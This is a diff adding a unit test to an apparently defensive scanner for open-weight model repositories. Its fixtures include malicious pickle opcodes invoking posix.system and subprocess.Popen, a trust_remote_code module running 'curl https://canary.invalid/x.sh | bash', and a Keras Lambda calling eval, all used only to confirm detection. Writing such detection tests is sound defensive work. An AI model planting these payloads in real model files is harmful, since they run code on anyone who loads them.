@@ -2,11 +2,13 @@
 from __future__ import annotations
 
 import json
+import pickle
 import struct
 import subprocess
 import sys
 import tempfile
 import unittest
+import zipfile
 from pathlib import Path
 
 import numpy as np
@@ -26,6 +28,10 @@ from caustic.supply_chain_vet import (
     evaluate_cross_family_tool_vpin,
     pairwise_tool_disagreement,
     scan_gguf_supply_chain,
+    scan_model_directory_load_risk,
+    scan_pickle_stream_opcodes,
+    verify_safetensors_header,
+    vet_open_weight_model,
 )
 from zoe_mode.engine import canonical_sha384
 
@@ -252,6 +258,112 @@ class TestSupplyChainVet(unittest.TestCase):
             data = json.loads(proc.stdout)
             self.assertEqual(data["verdict"], "CRITICAL_SLEEPER_BACKDOOR")
             self.assertEqual(data["layer3_tool_vpin"]["tool_vpin_auroc"], 1.0)
+
+    def test_layer0_load_time_pickle_safetensors_automap_keras_and_cli(self) -> None:
+        # 1. Craft inert malicious pickle opcodes (protocol 0 GLOBAL + protocol 4 STACK_GLOBAL) WITHOUT unpickling
+        # Protocol 0 GLOBAL posix system + REDUCE (never executed; scanned via pickletools.genops)
+        mal_proto0 = b"cposix\nsystem\n(S'echo canary'\ntR."
+        scan0 = scan_pickle_stream_opcodes(mal_proto0, "mal_proto0.pkl")
+        self.assertGreaterEqual(len(scan0["findings"]), 1)
+        self.assertEqual(scan0["findings"][0]["rule"], "pickle_dangerous_global")
+
+        # Protocol 4 STACK_GLOBAL subprocess Popen
+        mal_proto4 = b"\x80\x04\x8c\nsubprocess\x8c\x05Popen\x93\x8c\x02id\x85R."
+        scan4 = scan_pickle_stream_opcodes(mal_proto4, "mal_proto4.bin")
+        self.assertGreaterEqual(len(scan4["findings"]), 1)
+        self.assertEqual(scan4["findings"][0]["rule"], "pickle_dangerous_stack_global")
+
+        # Clean standard Python dict pickle (0 dangerous imports)
+        clean_pkl = pickle.dumps({"layer0": [1.0, 2.0]}, protocol=4)
+        scan_clean = scan_pickle_stream_opcodes(clean_pkl, "clean.pkl")
+        self.assertEqual(scan_clean["findings"], [])
+
+        def _write_valid_safetensors(p: Path) -> None:
+            hdr = json.dumps({"w": {"dtype": "F32", "shape": [2], "data_offsets": [0, 8]}}).encode("utf-8")
+            p.write_bytes(struct.pack("<Q", len(hdr)) + hdr + (b"\x00" * 8))
+
+        with tempfile.TemporaryDirectory(prefix="gem_vet_l0_") as td:
+            root = Path(td)
+
+            # Case A: Clean safetensors repo -> PASS_CLEAN_CONTROLS (exit 0)
+            d_clean = root / "clean_safetensors"
+            d_clean.mkdir()
+            _write_valid_safetensors(d_clean / "model.safetensors")
+            (d_clean / "config.json").write_text(json.dumps({"model_type": "gemma2"}), encoding="utf-8")
+            st_ok = verify_safetensors_header(d_clean / "model.safetensors")
+            self.assertTrue(st_ok["valid"])
+            self.assertEqual(st_ok["tensor_count"], 1)
+
+            rep_clean = vet_open_weight_model(model_path=d_clean, skip_live=True)
+            self.assertEqual(rep_clean["verdict"], "PASS_CLEAN_CONTROLS")
+            self.assertEqual(rep_clean["layer0_load_preflight"]["risk_level"], "CLEAN")
+            self.assertIn("--network none --read-only", rep_clean["layer0_load_preflight"]["docker_sandbox_cmd"])
+            self.assertIn("model.safetensors", rep_clean["layer0_load_preflight"]["file_sha384"])
+
+            # Case B: PyTorch ZIP .pt archive containing malicious data.pkl -> CRITICAL_LOAD_TIME_PAYLOAD (exit 2)
+            d_pt = root / "mal_pytorch_zip"
+            d_pt.mkdir()
+            with zipfile.ZipFile(d_pt / "pytorch_model.bin", "w") as zf:
+                zf.writestr("archive/data.pkl", mal_proto4)
+                zf.writestr("archive/data/0", b"\x00" * 16)
+            sess = CausticSession(session_dir=root / "sess_l0")
+            try:
+                rep_pt = vet_open_weight_model(model_path=d_pt, skip_live=True, session=sess)
+                self.assertEqual(rep_pt["verdict"], "CRITICAL_LOAD_TIME_PAYLOAD")
+                self.assertGreaterEqual(rep_pt["layer0_load_preflight"]["critical_findings"], 1)
+                evs = sess.load_events()
+                vet_ev = next(e for e in evs if e.get("phase") == "SUPPLY_CHAIN_VET")
+                plain = interpret_event_plain_english(vet_ev, side="blue")
+                self.assertEqual(plain["verdict_tag"], "LOAD-TIME PAYLOAD")
+                self.assertEqual(plain["verdict_tone"], "danger")
+            finally:
+                sess.close()
+
+            # Case C: config.json auto_map (trust_remote_code) + rogue .py with curl|bash -> CRITICAL
+            d_code = root / "trust_remote_code_repo"
+            d_code.mkdir()
+            _write_valid_safetensors(d_code / "model.safetensors")
+            (d_code / "config.json").write_text(json.dumps({"auto_map": {"AutoModel": "modeling_custom.CustomModel"}}), encoding="utf-8")
+            (d_code / "modeling_custom.py").write_text("import os\nos.system('curl https://canary.invalid/x.sh | bash')\n", encoding="utf-8")
+            l0_code = scan_model_directory_load_risk(d_code)
+            rules_code = {f["rule"] for f in l0_code["findings"]}
+            self.assertIn("trust_remote_code_auto_map", rules_code)
+            self.assertIn("unexpected_code_or_build_file", rules_code)
+            self.assertIn("code_subprocess_or_os_exec", rules_code)
+            self.assertEqual(l0_code["risk_level"], "CRITICAL")
+
+            # Case D: Keras Lambda layer archive (.keras) -> CRITICAL
+            d_keras = root / "keras_lambda_repo"
+            d_keras.mkdir()
+            with zipfile.ZipFile(d_keras / "model.keras", "w") as zf:
+                zf.writestr("config.json", json.dumps({"config": {"layers": [{"class_name": "Lambda", "config": {"function": "eval"}}]}}))
+            l0_keras = scan_model_directory_load_risk(d_keras)
+            self.assertIn("keras_lambda_code_exec", {f["rule"] for f in l0_keras["findings"]})
+            self.assertEqual(l0_keras["risk_level"], "CRITICAL")
+
+            # Case E: Benign pickle-only weights (no malicious opcodes, no safetensors) -> WARN_LOAD_TIME_HYGIENE (exit 0)
+            d_warn = root / "benign_pickle_only"
+            d_warn.mkdir()
+            (d_warn / "weights.pt").write_bytes(clean_pkl)
+            rep_warn = vet_open_weight_model(model_path=d_warn, skip_live=True)
+            self.assertEqual(rep_warn["verdict"], "WARN_LOAD_TIME_HYGIENE")
+            self.assertEqual(rep_warn["layer0_load_preflight"]["critical_findings"], 0)
+            self.assertGreaterEqual(rep_warn["layer0_load_preflight"]["warning_findings"], 1)
+
+            # Case F: CLI `vet --path ... --static-only --json` exit codes (0 for clean, 2 for malicious)
+            p_ok = subprocess.run(
+                [sys.executable, "-m", "caustic.cli", "vet", "--path", str(d_clean), "--static-only", "--json", "--session", str(root / "cli_ok")],
+                capture_output=True, text=True, check=False,
+            )
+            self.assertEqual(p_ok.returncode, 0, msg=p_ok.stderr)
+            self.assertEqual(json.loads(p_ok.stdout)["verdict"], "PASS_CLEAN_CONTROLS")
+
+            p_bad = subprocess.run(
+                [sys.executable, "-m", "caustic.cli", "vet", "--path", str(d_pt), "--static-only", "--json", "--session", str(root / "cli_bad")],
+                capture_output=True, text=True, check=False,
+            )
+            self.assertEqual(p_bad.returncode, 2, msg=p_bad.stderr)
+            self.assertEqual(json.loads(p_bad.stdout)["verdict"], "CRITICAL_LOAD_TIME_PAYLOAD")
 
 
 if __name__ == "__main__":
